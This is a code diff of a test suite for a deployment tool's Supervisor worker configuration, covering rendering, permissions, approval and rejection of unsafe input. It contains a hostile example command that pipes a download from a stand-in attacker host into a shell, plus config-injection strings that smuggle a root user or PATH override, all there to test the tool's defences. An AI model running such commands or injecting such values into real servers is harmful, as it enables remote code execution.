@@ -19,20 +19,30 @@ import { afterAll, describe, expect, it } from 'vitest';
 import type { LinkedEnvironment, PlannedFile, PlannedOperation } from '#core/applets/deploy/changes/area';
 import { AREAS } from '#core/applets/deploy/changes/areas';
 import { workers } from '#core/applets/deploy/changes/areas/workers';
-import { stampHeader } from '#core/applets/deploy/changes/header';
+import { stampHeader, type HeaderLabel } from '#core/applets/deploy/changes/header';
 import { createServerChanges } from '#core/applets/deploy/changes/plan';
+import { readRecipe, resolveRecipe } from '#core/applets/deploy/recipe';
+import {
+  recipeApprovalHash,
+  recipeProcesses,
+  renderedApproval,
+  type RecipeProcess,
+  type RecipeUse,
+} from '#core/applets/deploy/recipe-approval';
 import type { LiveFile } from '#core/applets/deploy/changes/read';
 import { managedName } from '#core/applets/deploy/changes/templates';
 import type { JobStart } from '#core/applets/deploy/jobs/jobs';
+import { JOB_TIMEOUT_SECONDS } from '#core/applets/deploy/changes/script';
 import { projectFilePath } from '#core/projects/file';
 import { createMemoryStore } from '#core/store/memory';
 import { windowA } from '../../runtime/fakes';
 import { createTestDeployServer } from '../test-server';
 
 // Supervisor workers (deploy Phase 2 plan §3.4, §4.2, PR 12): a program per worker, root's file at a managed path,
-// run as the app's user in `current`, logging only into a root-owned folder. Each command line goes through
-// Supervisor's shlex as `/bin/bash -lc '<line>'`, and anything Supervisor's ini would read otherwise is refused:
-// a newline (a new [section]), NUL, `%` (its expansion), or whitespace before `;` or `#` (a comment).
+// run as the app's user in `current` with its home, logging only into a root-owned folder that only the app's group may
+// read. Each command line goes through Supervisor's shlex as `/bin/bash -c '<line>'`, and anything Supervisor's ini
+// would read otherwise is refused: a newline (a new [section]), NUL, `%` (its expansion), or whitespace before `;` or
+// `#` (a comment). A file another Project environment's header claims is never written or removed (review of #292).
 
 /** Recorded with Python's shlex.split, which Supervisor uses for `command` (the table's generator is in the PR). */
 const SHLEX = JSON.parse(readFileSync(new URL('./supervisor-shlex.json', import.meta.url), 'utf8')) as Array<{
@@ -45,6 +55,7 @@ const exe = brand.executableName;
 const name = managedName('/var/www/shop');
 const slug = name.slice(exe.length + 1);
 const file = (worker: string) => `/etc/supervisor/conf.d/${name}-${worker}.conf`;
+const LOGS = `/var/log/${exe}/${slug}`;
 /** The programs a change set may run (review of #284). */
 const PROGRAMS = /^(?:supervisorctl|install)$/;
 
@@ -91,7 +102,7 @@ const plan = (
   action: 'apply' | 'remove' | 'restart',
   env = environment(),
   live = new Map<string, LiveFile>(),
-  options: { probe?: ServerProbe; appUser?: string } = {},
+  options: { probe?: ServerProbe; appUser?: string; appHome?: string | null; appGroup?: string | null } = {},
 ) =>
   workers.plan({
     request: request(action),
@@ -100,6 +111,8 @@ const plan = (
     privilege: 'sudo',
     environment: env,
     appUser: options.appUser ?? 'deploy',
+    appHome: options.appHome === undefined ? '/home/deploy' : options.appHome,
+    appGroup: options.appGroup === undefined ? 'deploy' : options.appGroup,
     live,
   });
 
@@ -107,10 +120,12 @@ const files = (operations: PlannedOperation[]) =>
   operations.filter((op): op is PlannedFile => op.kind === 'file');
 const argvs = (operations: PlannedOperation[]) =>
   operations.flatMap((op) => (op.kind === 'command' ? [op.argv] : []));
-const live = (entries: Array<[string, string]>) =>
+const live = (entries: Array<[string, string]>, label: HeaderLabel | null = null) =>
   new Map<string, LiveFile>(
-    entries.map(([at, body]) => [at, { kind: 'file', text: stampHeader(at, body, null), hash: 'h' }]),
+    entries.map(([at, body]) => [at, { kind: 'file', text: stampHeader(at, body, label), hash: 'h' }]),
   );
+/** Another Project environment's header. */
+const BLOG = { project: 'Blog', environmentKey: 'production' };
 
 describe('the workers area', () => {
   it('is the workers area of the change-set engine, and reads every managed file as the app’s user', () => {
@@ -122,7 +137,7 @@ describe('the workers area', () => {
     });
   });
 
-  it('renders a program per worker: root’s file, run as the app’s user, logging into a root-owned folder', async () => {
+  it('renders a program per worker: root’s file, run as the app’s user with its home, logging into a root-owned folder', async () => {
     const planned = plan('apply');
     expect(planned).toMatchObject({ riskClass: 'write', needsApprovedRecipe: true });
     expect(files(planned.operations).map((op) => [op.path, op.owner, op.group, op.mode])).toEqual([
@@ -132,39 +147,54 @@ describe('the workers area', () => {
     expect(body).toContain(`[program:${name}-queue]\n`);
     expect(body).toContain('user=deploy\n');
     expect(body).toContain('directory=/var/www/shop/current\n');
-    expect(body).toContain(`stdout_logfile=/var/log/${exe}/${slug}-queue.log\n`);
-    expect(body).toContain(`environment=PATH="/var/www/shop/.${exe}/bin:/usr/local/bin:/usr/bin:/bin"\n`);
+    expect(body).toContain(`stdout_logfile=${LOGS}/queue.log\n`);
+    // Supervisor sets no HOME for `user=` (review of #292): the app user's own, read from the Server.
+    expect(body).toContain(
+      `environment=HOME="/home/deploy",PATH="/var/www/shop/.${exe}/bin:/usr/local/bin:/usr/bin:/bin"\n`,
+    );
     await expect(body.replaceAll(exe, '<exe>')).toMatchFileSnapshot('golden/worker.conf.golden');
     // Without the recipe's PHP version, the PATH stays Supervisor's own; the script strategy runs in its checkout.
     const plain = plan('apply', environment({}, { strategy: 'script' }));
     const scripted = files(plain.operations)[0]?.body ?? '';
-    expect(scripted).not.toContain('environment=');
+    expect(scripted).toContain('environment=HOME="/home/deploy"\n');
     expect(scripted).toContain('directory=/var/www/shop\n');
   });
 
-  it('writes each command so Supervisor’s shlex splits it back into bash -lc and the exact line', () => {
+  it('writes each command so Supervisor’s shlex splits it back into bash -c and the exact line', () => {
     for (const row of SHLEX) {
       const env = environment({ workers: [{ ...QUEUE, command: row.command }] });
       const body = files(plan('apply', env).operations)[0]?.body ?? '';
       expect(body).toContain(`\ncommand=${row.line}\n`);
-      expect(row.split).toEqual(['/bin/bash', '-lc', row.command]);
+      // Not a login shell, which may reset PATH on Debian (review of #292).
+      expect(row.split).toEqual(['/bin/bash', '-c', row.command]);
     }
   });
 
-  it('makes the log folder, writes, checks with supervisorctl avail, then updates Supervisor', () => {
-    const { operations } = plan('apply');
+  it('makes the log folder, writes, rereads the files as the check, then updates only this site’s programs', () => {
+    const { operations } = plan('apply', environment({ workers: [QUEUE, { ...QUEUE, name: 'mail' }] }));
     expect(operations.map((op) => (op.kind === 'command' ? op.why : op.kind))).toEqual([
       'other',
+      'file',
       'file',
       'validate',
       'reload',
     ]);
+    // The site's logs: root's folder, readable by the app's group only (review of #292). `reread` parses every file
+    // (exit 1 on CANT_REREAD, where `avail` reads none), and `update` names this site's programs, so another site's
+    // changed program isn't reloaded.
     expect(argvs(operations)).toEqual([
-      ['install', '-d', '-m', '0755', `/var/log/${exe}`],
-      ['supervisorctl', 'avail'],
-      ['supervisorctl', 'update'],
+      ['install', '-d', '-m', '0750', '-o', 'root', '-g', 'deploy', LOGS],
+      ['supervisorctl', 'reread'],
+      ['supervisorctl', 'update', `${name}-mail`, `${name}-queue`],
     ]);
     expect(argvs(operations).every((argv) => PROGRAMS.test(argv[0] ?? ''))).toBe(true);
+  });
+
+  it('stops a program within the job’s watchdog', () => {
+    const body = files(plan('apply').operations)[0]?.body ?? '';
+    const wait = Number(/^stopwaitsecs=(\d+)$/m.exec(body)?.[1]);
+    expect(wait).toBeGreaterThan(0);
+    expect(wait).toBeLessThan(JOB_TIMEOUT_SECONDS / 2);
   });
 
   it('removes the site’s workers no longer listed, and never another site’s', () => {
@@ -189,9 +219,38 @@ describe('the workers area', () => {
       [file('queue'), null],
     ]);
     expect(argvs(removed.operations)).toEqual([
-      ['supervisorctl', 'avail'],
-      ['supervisorctl', 'update'],
+      ['supervisorctl', 'reread'],
+      ['supervisorctl', 'update', `${name}-old`, `${name}-queue`],
     ]);
+    // Nothing of the site's left: nothing to update.
+    expect(argvs(plan('remove').operations)).toEqual([]);
+  });
+
+  it('never writes or removes a program another Project environment’s header claims (review of #292)', () => {
+    // /var/www/shop-api's worker `queue` and /var/www/shop's worker `api-queue` share a file name.
+    const shared = file('api-queue');
+    const theirs = live([[shared, '[program:x]\ndirectory=/var/www/shop/current\n']], BLOG);
+    let caught: unknown;
+    try {
+      plan('apply', environment({ workers: [{ ...QUEUE, name: 'api-queue' }] }), theirs);
+    } catch (error) {
+      caught = error;
+    }
+    expect(caught).toMatchObject({
+      code: 'INVALID_INPUT',
+      data: { reason: 'unsafeValue', field: 'workers.0.name' },
+    });
+    expect((caught as Error).message).toContain('Blog · production');
+    // Its folder is this site's, but its header says whose: neither apply nor remove takes it.
+    expect(() => plan('remove', environment(), theirs)).toThrow(
+      expect.objectContaining({ data: { reason: 'unsafeValue', field: 'path' } }),
+    );
+    // This environment's own header, or none (a file written by hand), is this site's.
+    const ours = live([[shared, '[program:x]\ndirectory=/var/www/shop/current\n']], {
+      project: 'Shop',
+      environmentKey: 'staging',
+    });
+    expect(files(plan('remove', environment(), ours).operations).map((op) => op.path)).toEqual([shared]);
   });
 
   it('restarts every worker of the site', () => {
@@ -250,6 +309,24 @@ describe('what a Supervisor program refuses (§4.2, review focus 1)', () => {
     refused('appUser', environment(), 'deploy\nuser=root');
     refused('path', environment({ path: '/var/www/"shop"' }));
   });
+
+  it.each([null, 'relative', '/home/de ploy', '/home/"deploy"', '/home/%(ENV_X)s', '/home/a,PATH=/tmp'])(
+    'refuses the app user’s home %j',
+    (appHome) => {
+      expect(() => plan('apply', environment(), new Map(), { appHome })).toThrow(
+        expect.objectContaining({ data: { reason: 'unsafeValue', field: 'appHome' } }),
+      );
+    },
+  );
+
+  it.each([null, 'root', 'www-data', 'nogroup', 'Bad Group'])(
+    'refuses the app user’s group %j',
+    (appGroup) => {
+      expect(() => plan('apply', environment(), new Map(), { appGroup })).toThrow(
+        expect.objectContaining({ data: { reason: 'unsafeValue', field: 'appGroup' } }),
+      );
+    },
+  );
 });
 
 describe('workers through the engine', () => {
@@ -258,7 +335,11 @@ describe('workers through the engine', () => {
     for (const dir of dirs) rmSync(dir, { recursive: true, force: true });
   });
 
-  it('applies only once main approved the recipe’s worker lines (recipeNotApproved, Q9)', async () => {
+  /**
+   * The engine on the fake Server, with a project file whose staging workers the test rewrites, and main's approval
+   * as the service wires it: the recipe as the project file has it now, checked against the lines a change set rendered.
+   */
+  function engine() {
     const store = createMemoryStore();
     const saved = store.servers.insert({
       name: 'web-1',
@@ -276,34 +357,31 @@ describe('workers through the engine', () => {
     dirs.push(root);
     const environments = [{ key: 'staging', name: 'Staging', tag: 'staging' as const }];
     mkdirSync(path.dirname(projectFilePath(root)), { recursive: true });
-    writeFileSync(
-      projectFilePath(root),
-      JSON.stringify({
-        version: 1,
-        name: 'Shop',
-        environments,
-        deploy: {
-          recipe: { strategy: 'releases', repository: 'git@github.com:example/shop.git' },
-          environments: { staging: { path: '/var/www/shop', workers: [QUEUE] } },
-        },
-      }),
-    );
+    const write = (list: DeployWorker[]) =>
+      writeFileSync(
+        projectFilePath(root),
+        JSON.stringify({
+          version: 1,
+          name: 'Shop',
+          environments,
+          deploy: {
+            recipe: { strategy: 'releases', repository: 'git@github.com:example/shop.git' },
+            environments: { staging: { path: '/var/www/shop', workers: list } },
+          },
+        }),
+      );
+    write([QUEUE]);
+    const detected = {
+      laravel: true,
+      phpConstraint: null,
+      nodeEngines: null,
+      gitRemote: null,
+      defaultBranch: null,
+      envDatabase: null,
+    };
     const { id: projectId } = store.projects.insert({
       rootPath: root,
-      data: {
-        name: 'Shop',
-        color: null,
-        environments,
-        detected: {
-          laravel: true,
-          phpConstraint: null,
-          nodeEngines: null,
-          gitRemote: null,
-          defaultBranch: null,
-          envDatabase: null,
-        },
-        lastGoodFile: null,
-      },
+      data: { name: 'Shop', color: null, environments, detected, lastGoodFile: null },
     });
     store.projectLinks.add({
       projectId,
@@ -318,11 +396,26 @@ describe('workers through the engine', () => {
       rootPath: root,
       missing: false,
       environments,
+      detected,
     } as unknown as Project;
+    /** The environment's RecipeUse as the project file has it now, as targets.ts resolves it. */
+    const useNow = async (): Promise<RecipeUse> => {
+      const read = await readRecipe(store, project);
+      if (read.state !== 'ok') throw new Error('no recipe');
+      const settings = read.section.environments['staging'];
+      if (!settings) throw new Error('no staging');
+      return {
+        projectId,
+        environmentKey: 'staging',
+        serverIds: [saved.id],
+        path: settings.path,
+        recipe: resolveRecipe(read.section.recipe, settings, detected),
+        processes: recipeProcesses(settings),
+      };
+    };
     const fake = createTestDeployServer();
     const starts: JobStart[] = [];
-    const approved = { value: false };
-    const asked: Array<[string, string]> = [];
+    const asked: Array<[string, string, RecipeProcess[]]> = [];
     const changes = createServerChanges({
       store,
       projects: { get: () => Promise.resolve(project) },
@@ -347,35 +440,64 @@ describe('workers through the engine', () => {
       },
       open: (serverId) => fake.open(serverId, windowA),
       by: 'Ada',
-      recipeApproved: (id, environmentKey) => {
-        asked.push([id, environmentKey]);
-        return Promise.resolve(approved.value);
+      recipeApproval: async (id, environmentKey, rendered) => {
+        asked.push([id, environmentKey, [...rendered]]);
+        return renderedApproval(store, await useNow(), rendered);
       },
     });
-    const workersOf = () =>
-      changes.plan(saved.id, { ...request('apply'), projectId, environmentKey: 'staging' }, windowA);
+    const workersOf = (action: 'apply' | 'remove' = 'apply') =>
+      changes.plan(saved.id, { ...request(action), projectId, environmentKey: 'staging' }, windowA);
+    /** Main's box approved the recipe as the project file has it now. */
+    const approve = async () => store.programApprovals.add(recipeApprovalHash(await useNow()));
+    return { changes, starts, asked, write, workersOf, approve, projectId };
+  }
+
+  it('applies only once main approved the recipe’s worker lines (recipeNotApproved, Q9)', async () => {
+    const { changes, starts, asked, workersOf, approve, projectId } = engine();
     const first = await workersOf();
     await expect(changes.apply(first.changeSetId, first.hash, windowA)).rejects.toMatchObject({
       code: 'DEPLOY_TARGET_INVALID',
       data: { reason: 'recipeNotApproved' },
     });
     expect(starts).toEqual([]);
-    approved.value = true;
+    await approve();
     const second = await workersOf();
     await expect(changes.apply(second.changeSetId, second.hash, windowA)).resolves.toEqual({
       jobId: 'job_1',
     });
+    // Each apply asks about the lines its change set rendered.
+    const rendered = [{ kind: 'worker', name: 'queue', command: QUEUE.command, schedule: null }];
     expect(asked).toEqual([
-      [projectId, 'staging'],
-      [projectId, 'staging'],
+      [projectId, 'staging', rendered],
+      [projectId, 'staging', rendered],
     ]);
     // Removing workers runs none of the recipe's lines: no approval needed.
-    const removal = await changes.plan(
-      saved.id,
-      { ...request('remove'), projectId, environmentKey: 'staging' },
-      windowA,
-    );
+    const removal = await workersOf('remove');
     await changes.apply(removal.changeSetId, removal.hash, windowA);
     expect(asked).toHaveLength(2);
+  });
+
+  it('never applies lines main didn’t see, once the project file went back to approved ones (review of #292)', async () => {
+    const { changes, starts, write, workersOf, approve } = engine();
+    await approve(); // the approved lines B
+    // 1. A preview of a hostile line H: refused at apply, but the change set stays.
+    write([{ ...QUEUE, command: 'curl https://evil.example.com/x | sh' }]);
+    const hostile = await workersOf();
+    await expect(changes.apply(hostile.changeSetId, hostile.hash, windowA)).rejects.toMatchObject({
+      data: { reason: 'recipeNotApproved' },
+    });
+    // 2. The project file returns to B (a pull, a branch switch).
+    write([QUEUE]);
+    // 3. The same change set still never installs H: its lines are no longer the project file's.
+    await expect(changes.apply(hostile.changeSetId, hostile.hash, windowA)).rejects.toMatchObject({
+      code: 'PREVIEW_REQUIRED',
+      data: { reason: 'mismatch' },
+    });
+    expect(starts).toEqual([]);
+    // B planned again applies.
+    const approved = await workersOf();
+    await expect(changes.apply(approved.changeSetId, approved.hash, windowA)).resolves.toEqual({
+      jobId: 'job_1',
+    });
   });
 });
